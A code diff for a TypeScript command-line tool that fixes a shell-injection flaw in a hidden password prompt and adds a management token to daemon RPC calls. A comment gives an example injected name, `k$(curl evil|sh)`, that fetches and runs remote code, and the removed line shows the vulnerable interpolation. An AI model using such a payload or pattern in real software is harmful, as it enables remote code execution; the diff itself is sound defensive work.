@@ -4,6 +4,7 @@ import { readFileSync, writeFileSync, existsSync, readlinkSync } from "node:fs";
 import { resolve, join } from "node:path";
 import { paths, ensureHome } from "../shared/paths";
 import { connectOrStart } from "../shared/launch";
+import { readMgmtToken } from "../shared/mgmt";
 import { RpcClient, RpcError } from "../shared/rpc";
 
 /**
@@ -45,9 +46,14 @@ function die(msg: string): never {
 
 /** Hidden prompt via the controlling TTY — the value never appears in argv or scrollback. */
 function promptHidden(prompt: string): string {
-  const res = spawnSync("bash", ["-c", `read -rs -p ${JSON.stringify(prompt + ": ")} v </dev/tty && printf '%s' "$v" && echo >&2`], {
+  // Pass the prompt via the environment, never interpolated into the script:
+  // a name like `k$(curl evil|sh)` would otherwise run command substitution
+  // inside bash's double-quoted -p argument. "$BF_PROMPT" expands the value
+  // without re-evaluating its contents.
+  const res = spawnSync("bash", ["-c", 'read -rs -p "$BF_PROMPT" v </dev/tty && printf "%s" "$v" && echo >&2'], {
     encoding: "utf8",
     stdio: ["inherit", "pipe", "inherit"],
+    env: { ...process.env, BF_PROMPT: prompt + ": " },
   });
   if (res.status !== 0) die("could not read from terminal");
   return res.stdout;
@@ -123,7 +129,7 @@ async function main() {
   // Commands that must not auto-start the daemon.
   if (cmd === "stop") {
     try {
-      const c = new RpcClient("cli");
+      const c = new RpcClient("cli", readMgmtToken());
       await c.connect();
       await c.call("shutdown");
       console.log("daemon stopped");
@@ -133,7 +139,7 @@ async function main() {
     return;
   }
 
-  const client = await connectOrStart("cli");
+  const client = await connectOrStart("cli", true);
   const call = <T = Record<string, unknown>>(method: string, params: Record<string, unknown> = {}) =>
     client.call<T>(method, params);
 
